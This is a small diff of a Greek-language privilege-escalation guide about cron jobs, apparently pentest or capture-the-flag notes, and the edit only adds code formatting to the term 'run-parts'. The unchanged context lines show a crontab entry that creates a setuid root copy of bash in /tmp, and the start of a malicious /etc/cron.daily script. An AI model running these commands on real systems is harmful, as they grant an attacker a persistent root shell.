@@ -119,7 +119,7 @@ grep -R "run-parts\\|cron" /etc/crontab /etc/cron.* /etc/cron.d 2>/dev/null
 echo '* * * * * root cp /bin/bash /tmp/rootbash && chown root:root /tmp/rootbash && chmod 4777 /tmp/rootbash' >> /etc/crontab
 ```
 
-Αν μπορείς να γράψεις μόνο σε έναν κατάλογο cron που χρησιμοποιείται από το run-parts, άφησε εκεί ένα εκτελέσιμο αρχείο:
+Αν μπορείς να γράψεις μόνο σε έναν κατάλογο cron που χρησιμοποιείται από το `run-parts`, άφησε εκεί ένα εκτελέσιμο αρχείο:
 
 ```bash
 cat > /etc/cron.daily/backup <<'EOF'
